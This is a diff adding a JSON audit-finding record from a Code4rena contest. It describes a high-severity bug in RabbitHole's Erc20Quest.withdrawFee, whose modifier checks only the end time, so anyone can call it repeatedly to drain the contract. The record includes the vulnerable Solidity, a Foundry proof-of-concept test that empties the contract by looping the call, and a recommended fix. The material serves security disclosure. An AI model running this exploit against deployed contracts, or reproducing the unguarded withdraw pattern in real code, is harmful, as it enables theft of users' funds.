@@ -1,0 +1,389 @@
+{
+  "assignment": {
+    "category": "access_control",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "access_control.missing_access_control"
+    ],
+    "subcategory": "missing_access_control"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "## Lines of code\n\nhttps://github.com/rabbitholegg/quest-protocol/blob/8c4c1f71221570b14a0479c216583342bd652d8d/contracts/Erc20Quest.sol#L102-L104\n\n\n## Vulnerability details\n\nThe `withdrawFee` function present in the `Erc20Quest` contract can be used to withdraw protocol fees after a quest has ended, which are sent to the protocol fee recipient address:\n\nhttps://github.com/rabbitholegg/quest-protocol/blob/8c4c1f71221570b14a0479c216583342bd652d8d/contracts/Erc20Quest.sol#L102-L104\n\n```solidity\nfunction withdrawFee() public onlyAdminWithdrawAfterEnd {\n    IERC20(rewardToken).safeTransfer(protocolFeeRecipient, protocolFee());\n}\n```\n\nThis function doesn't provide any kind of protection and can be called multiple times, which will send more tokens than intended to the protocol fee recipient, stealing funds from the contract.\n\n## Impact\n\nThe `withdrawFee` function can be called multiples after a quest has ended, potentially stealing funds from other people. The contract may have funds from unclaimed receipts (i.e. users that have completed the quest, redeemed their receipt but haven't claimed their rewards yet) and remaining tokens from participants who didn't complete the quest, which can be claimed back by the owner of the quest.\n\nNote also that the `onlyAdminWithdrawAfterEnd` modifier, even though it indicates that an \"admin\" should be allowed to call this function, only validates the quest end time and fails to provide any kind of access control:\n\nhttps://github.com/rabbitholegg/quest-protocol/blob/8c4c1f71221570b14a0479c216583342bd652d8d/contracts/Quest.sol#L76-L79\n\n```solidity\nmodifier onlyAdminWithdrawAfterEnd() {\n    if (block.timestamp < endTime) revert NoWithdrawDuringClaim();\n    _;\n}\n```\n\nThis means that anyone could call this function, so even if the quest owner or the protocol fee recipient behave correctly, a griefer could potentially call this function right after the quest end time to remove all (or most) of the funds from the contract.\n\n## PoC\n\nIn the following demonstration, the `withdrawFee` function is called multiple times by a bad actor to remove all tokens from the quest contract.\n\n```solidity\ncontract AuditTest is Test {\n    address deployer;\n    uint256 signerPrivateKey;\n    address signer;\n    address royaltyRecipient;\n    address minter;\n    address protocolFeeRecipient;\n\n    QuestFactory factory;\n    ReceiptRenderer receiptRenderer;\n    RabbitHoleReceipt receipt;\n    TicketRenderer ticketRenderer;\n    RabbitHoleTickets tickets;\n    ERC20 token;\n\n    function setUp() public {\n        deployer = makeAddr(\"deployer\");\n        signerPrivateKey = 0x123;\n        signer = vm.addr(signerPrivateKey);\n        vm.label(signer, \"signer\");\n        royaltyRecipient = makeAddr(\"royaltyRecipient\");\n        minter = makeAddr(\"minter\");\n        protocolFeeRecipient = makeAddr(\"protocolFeeRecipient\");\n\n        vm.startPrank(deployer);\n\n        // Receipt\n        receiptRenderer = new ReceiptRenderer();\n        RabbitHoleReceipt receiptImpl = new RabbitHoleReceipt();\n        receipt = RabbitHoleReceipt(\n            address(new ERC1967Proxy(address(receiptImpl), \"\"))\n        );\n        receipt.initialize(\n            address(receiptRenderer),\n            royaltyRecipient,\n            minter,\n            0\n        );\n\n        // factory\n        QuestFactory factoryImpl = new QuestFactory();\n        factory = QuestFactory(\n            address(new ERC1967Proxy(address(factoryImpl), \"\"))\n        );\n        factory.initialize(signer, address(receipt), protocolFeeRecipient);\n        receipt.setMinterAddress(address(factory));\n\n        // tickets\n        ticketRenderer = new TicketRenderer();\n        RabbitHoleTickets ticketsImpl = new RabbitHoleTickets();\n        tickets = RabbitHoleTickets(\n            address(new ERC1967Proxy(address(ticketsImpl), \"\"))\n        );\n        tickets.initialize(\n            address(ticketRenderer),\n            royaltyRecipient,\n            minter,\n            0\n        );\n\n        // ERC20 token\n        token = new ERC20(\"Mock ERC20\", \"MERC20\");\n        factory.setRewardAllowlistAddress(address(token), true);\n\n        vm.stopPrank();\n    }\n\n    function signReceipt(address account, string memory questId)\n        internal\n        view\n        returns (bytes32 hash, bytes memory signature)\n    {\n        hash = keccak256(abi.encodePacked(account, questId));\n        bytes32 message = ECDSA.toEthSignedMessageHash(hash);\n        (uint8 v, bytes32 r, bytes32 s) = vm.sign(signerPrivateKey, message);\n        signature = abi.encodePacked(r, s, v);\n    }\n\n    function claimReceipt(address account, string memory questId) internal {\n        (bytes32 hash, bytes memory signature) = signReceipt(account, questId);\n        vm.prank(account);\n        factory.mintReceipt(questId, hash, signature);\n    }\n    \n    function test_Erc20Quest_ProtocolFeeWithdrawMultipleTimes() public {\n        address alice = makeAddr(\"alice\");\n        address attacker = makeAddr(\"attacker\");\n\n        uint256 startTime = block.timestamp + 1 hours;\n        uint256 endTime = startTime + 1 hours;\n        uint256 totalParticipants = 1;\n        uint256 rewardAmountOrTokenId = 1 ether;\n        string memory questId = \"a quest\";\n\n        // create, fund and start quest\n        vm.startPrank(deployer);\n\n        Erc20Quest quest = Erc20Quest(\n            factory.createQuest(\n                address(token),\n                endTime,\n                startTime,\n                totalParticipants,\n                rewardAmountOrTokenId,\n                \"erc20\",\n                questId\n            )\n        );\n\n        uint256 rewards = totalParticipants * rewardAmountOrTokenId;\n        uint256 fees = (rewards * factory.questFee()) / 10_000;\n        deal(address(token), address(quest), rewards + fees);\n        quest.start();\n\n        vm.stopPrank();\n\n        // simulate at least one user claims a receipt\n        claimReceipt(alice, questId);\n\n        // simulate time elapses until the end of the quest\n        vm.warp(endTime);\n\n        // The following can be executed by attacker (griefer) or by the fee recipient\n        vm.startPrank(attacker);\n\n        uint256 protocolFee = quest.protocolFee();\n        uint256 withdrawCalls = (rewards + fees) / protocolFee;\n\n        for (uint256 i = 0; i < withdrawCalls; i++) {\n            quest.withdrawFee();\n        }\n\n        // Fee recipient has 100% of the funds\n        assertEq(token.balanceOf(protocolFeeRecipient), rewards + fees);\n        assertEq(token.balanceOf(address(quest)), 0);\n\n        vm.stopPrank();\n    }\n}\n```\n\n## Recommendation\n\nAdd a flag to the contract to indicate if protocol fees have been already withdrawn. Add a check to prevent the function from being called again.",
+    "contest_id": "208",
+    "contest_link": "https://code4rena.com/contests/2023-01-rabbithole-quest-protocol-contest",
+    "contest_prize_txt": "$36,500 USDC",
+    "finders_count": 65,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2023-01-rabbithole-findings/issues/605",
+    "id": "8851",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "doublesharp"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "HollaDieWaldfee"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "glcanvas"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "yixxas"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xngndev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "holme"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ladboy233"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "cryptonue"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "usmannk"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "peanuts"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "SovaSlava"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "bytes032"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "KmanOfficial"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Iurii3"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "carrotsmuggler"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "lukris02"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rbserver"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "sashik_eth"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "CodingNameKiki"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "tnevler"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "mahdikarimi"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "adriro"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "AkshaySrivastav"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "codeislight"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "IllIllI"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "fs0c"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Bauer"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hihen"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "cccz"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "peakbolt"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Ruhum"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "wait"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xRobocop"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Atarpara"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "trustindistrust"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hansfriese"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "chaduke"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hl_"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "horsefacts"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "M4TZ1P"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "zaskoh"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "mert_eren"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "mrpathfindr"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "prestoncodes"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "KIntern_NA"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ArmedGoose"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "MiniGlome"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "manikantanynala97"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "martin"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Garrett"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "omis"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "bin2chen"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "zadaru13"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ElKu"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "gzeon"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Lotus"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "evan"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xmrhoodie"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rvierdiiev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "timongty"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Access Control"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "51",
+    "protocol_name": "RabbitHole",
+    "protocols_protocol": {
+      "name": "RabbitHole",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Leveraged Farming"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-02-protocol-fees-can-be-withdrawn-multiple-times-in-erc20quest-code4rena-rabbithole-rabbithole-quest-protocol-contest-git",
+    "source_link": "https://code4rena.com/reports/2023-01-rabbithole",
+    "sponsor_link": "https://twitter.com/rabbithole_gg",
+    "sponsor_name": "RabbitHole",
+    "summary": "\nThe bug report is about a vulnerability in the `withdrawFee` function present in the `Erc20Quest` contract which can be used to withdraw protocol fees after a quest has ended. This function does not provide any kind of protection and can be called multiple times, resulting in the theft of funds from the contract. This can be done by anyone since the `onlyAdminWithdrawAfterEnd` modifier only validates the quest end time and fails to provide any kind of access control. \n\nThe impact of this bug is that the `withdrawFee` function can be called multiples after a quest has ended, potentially stealing funds from other people. The contract may have funds from unclaimed receipts and remaining tokens from participants who didn't complete the quest, which can be claimed back by the owner of the quest.\n\nA Proof of Concept is provided which demonstrates how the `withdrawFee` function can be called multiple times by a bad actor to remove all tokens from the quest contract. \n\nThe recommendation to fix this bug is to add a flag to the contract to indicate if protocol fees have been already withdrawn. Additionally, a check should be added to prevent the function from being called again.",
+    "title": "[H-02] Protocol fees can be withdrawn multiple times in Erc20Quest"
+  }
+}
